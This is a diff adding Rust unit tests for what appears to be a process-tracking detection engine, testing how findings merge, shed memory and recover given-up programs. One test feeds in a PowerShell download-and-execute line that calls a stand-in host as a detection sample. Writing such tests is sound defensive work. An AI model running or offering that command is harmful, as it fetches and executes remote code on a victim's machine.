@@ -2132,3 +2132,142 @@ fn by_bytes_the_largest_leave_and_by_number_the_size_does_not_count() {
     assert!(bench.engine.groups.contains_key(&small));
     bench.counted_right();
 }
+
+#[test]
+fn findings_that_join_know_what_each_gave_up() {
+    let mut bench = Bench::new();
+    let mut last = Vec::new();
+    for family in 0..2_u32 {
+        let first = 1_000 * (family + 1);
+        let end = long_chain(&mut bench, first, 62, 24_000);
+        hidden_shell(&mut bench, 1 + family, end);
+        last.push(end);
+    }
+    let older = finding_with(&bench, 1).expect("a finding");
+    let newer = finding_with(&bench, 2).expect("a finding");
+    assert_ne!(older, newer);
+    let given_up = |bench: &Bench, id: u64| bench.engine.groups[&id].given_up.len();
+    assert!(given_up(&bench, older) > 10 && given_up(&bench, newer) > 10);
+    bench.counted_right();
+    bench.engine.merge(older, newer);
+    assert!(given_up(&bench, older) > 20);
+    // By a program that only the one that is gone gave up.
+    hidden_shell(&mut bench, 3, 2_000);
+    assert_eq!(finding_with(&bench, 3), Some(older));
+    bench.counted_right();
+    bench.engine.close_group(older);
+    assert!(bench.engine.given_up.is_empty());
+    bench.counted_right();
+}
+
+#[test]
+fn a_program_given_up_comes_back_when_a_clue_is_about_it() {
+    let mut bench = Bench::new();
+    let last = long_chain(&mut bench, 1_000, 62, 24_000);
+    hidden_shell(&mut bench, 1, last);
+    let id = finding_with(&bench, 1).expect("a finding");
+    let top = super::tests::key(1_001);
+    assert!(bench.engine.groups[&id].given_up.contains(&top));
+    let image = bench.engine.processes[&top].image.clone().expect("known");
+    bench.send(super::tests::known_malware(&image.text));
+    let group = &bench.engine.groups[&id];
+    assert!(group.members.contains_key(&top) && !group.given_up.contains(&top));
+    let finding = bench.engine.finding(id).expect("open");
+    assert!(
+        finding
+            .programs
+            .iter()
+            .any(|program| program.process == top && program.image.is_some())
+    );
+    bench.counted_right();
+}
+
+#[test]
+fn the_possible_writers_of_a_value_are_not_given_up() {
+    let mut bench = Bench::new();
+    let last = long_chain(&mut bench, 1_000, 62, 24_000);
+    hidden_shell(&mut bench, 1, last);
+    // One of two programs wrote it, one of them in the family: they are in no chain of the clue.
+    bench.start(5, None, TOOL, "");
+    let long = format!(r"C:\Tools\{}\w.exe", "w".repeat(24_000));
+    bench.start(6, None, &long, "");
+    let mut written = hidden_value(0, 10);
+    if let EventKind::Autostart { suspects, .. } = &mut written {
+        suspects.extend([super::tests::key(5), super::tests::key(6)]);
+    }
+    let value = bench.send(written).remove(0).id;
+    let id = finding_with(&bench, 1).expect("a finding");
+    let id = bench.engine.merge(id, value);
+    bench.engine.dirty.insert(id);
+    hidden_shell(&mut bench, 2, last);
+    bench.engine.give_up_chain(id, 0, 0);
+    let group = &bench.engine.groups[&id];
+    for pid in [1, 2, 5, 6] {
+        assert!(group.members.contains_key(&super::tests::key(pid)), "{pid}");
+    }
+    assert!(!group.members.contains_key(&super::tests::key(1_060)));
+}
+
+#[test]
+fn what_no_clue_leads_to_any_more_is_not_remembered_as_given_up() {
+    let mut bench = Bench::new();
+    bench.start(1, None, TOOL, "");
+    let family = |bench: &mut Bench, first: u32| {
+        for level in 0..60 {
+            let parent = if level == 0 { 1 } else { first + level - 1 };
+            bench.start(first + level, Some(parent), TOOL, "");
+        }
+        hidden_shell(bench, first + 60, first + 59);
+    };
+    // Three times as many clues as a finding holds, each with sixty programs above it.
+    for index in 0..300 {
+        family(&mut bench, 1_000 + index * 100);
+    }
+    let id = finding_with(&bench, 1_000 + 299 * 100 + 60).expect("a finding");
+    let group = &bench.engine.groups[&id];
+    assert_eq!(group.entries.len(), 100);
+    assert!(group.given_up.len() <= 120 * 60, "{}", group.given_up.len());
+    bench.counted_right();
+}
+
+#[test]
+fn among_old_findings_the_size_does_not_count() {
+    let mut bench = Bench::with(limits());
+    bench.engine.limits.findings.bytes = 10 * MB;
+    let small = large_program(&mut bench, 0, 100);
+    bench.at += 1_000;
+    let large: Vec<u64> = (1..10)
+        .map(|index| large_program(&mut bench, index, 9_000))
+        .collect();
+    bench.at += 11 * MINUTE;
+    bench.start(500, None, TOOL, "");
+    bench.start(501, None, TOOL, "");
+    bench.engine.limits.findings.bytes = bench.engine.memory.findings.bytes - 1;
+    bench.engine.shed_findings();
+    // They gain nothing from staying, whatever they take: the oldest go.
+    assert!(!bench.engine.groups.contains_key(&small));
+    assert!(!bench.engine.groups.contains_key(&large[0]));
+    assert!(bench.engine.groups.contains_key(&large[8]));
+}
+
+#[test]
+fn a_program_given_up_comes_back_when_a_clue_turns_out_to_name_it() {
+    let mut bench = Bench::new();
+    let last = long_chain(&mut bench, 1_000, 62, 24_000);
+    hidden_shell(&mut bench, 1, last);
+    let id = finding_with(&bench, 1).expect("a finding");
+    // A script of a PowerShell whose start is not known yet, already in the finding.
+    let script = bench.send(EventKind::ScriptBlock {
+        process: Some(super::tests::key(3)),
+        text: "iex (New-Object Net.WebClient).DownloadString('http://a.invalid')".into(),
+        truncated: false,
+    });
+    bench.engine.merge(id, script[0].id);
+    let top = super::tests::key(1_001);
+    assert!(bench.engine.groups[&id].given_up.contains(&top));
+    // The finding shows which program started it.
+    bench.start(3, Some(1_001), POWERSHELL, "powershell");
+    let group = &bench.engine.groups[&id];
+    assert!(group.members.contains_key(&top) && !group.given_up.contains(&top));
+    bench.counted_right();
+}
